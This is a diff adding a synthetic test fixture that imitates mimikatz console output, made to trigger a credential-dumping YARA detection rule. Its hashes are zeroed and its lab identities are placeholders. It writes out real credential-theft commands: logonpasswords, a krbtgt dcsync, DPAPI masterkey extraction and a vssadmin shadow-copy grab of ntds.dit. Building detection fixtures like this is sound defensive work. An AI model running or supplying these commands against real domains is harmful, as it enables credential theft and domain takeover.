@@ -1,0 +1,48 @@
+# SYNTHETIC SAMPLE - invented for lab testing only. Not a real tool or real output.
+# Simulated credential-dumping tool output, created to exercise the
+# CredDumping_Tools YARA rule.
+
+  .#####.   mimikatz 2.2.0 (x64) - lab simulation
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://example.invalid/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent@gentilkiwi.com )
+  '#####'        > https://example.invalid/mimikatz
+
+mimikatz # privilege::debug
+Privilege '20' OK
+
+mimikatz # sekurlsa::logonpasswords
+
+Authentication Id : 0 ; 123456 (00000000:0001e240)
+Session           : Interactive from 1
+User Name         : labuser
+Domain            : LABDOMAIN
+Logon Server      : LAB-DC-01
+Logon Time        : 2026-12-09 08:15:00
+SID               : S-1-5-21-1111111111-2222222222-3333333333-1001
+        msv :
+         [00000003] Primary
+         * Username : labuser
+         * Domain   : LABDOMAIN
+         * NTLM     : 00000000000000000000000000000000
+         * SHA1     : 0000000000000000000000000000000000000000
+        tspkg :
+        wdigest :
+         * Username : labuser
+         * Domain   : LABDOMAIN
+         * Password : (null)
+
+mimikatz # lsadump::dcsync /domain:labdomain.local /user:krbtgt
+[DC] 'lab-dc-01.labdomain.local' will be the DC server
+[DC] 'lab-dc-01.labdomain.local' will be the DNS server
+Exporting domain controller information...
+Object RDN : krbtgt
+** SAM ACCOUNT **
+
+mimikatz # dpapi::masterkey /in:C:\Users\labuser\AppData\Roaming\Microsoft\Protect\S-1-5-21-1111111111-2222222222-3333333333-1001\00000000-0000-0000-0000-000000000000
+
+# Operator notes (synthetic): attempted to copy ntds.dit via vssadmin
+# shadow copy on the lab domain controller. No real system was touched.
+# vssadmin create shadow /for=C:
+# copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\ntds.dit
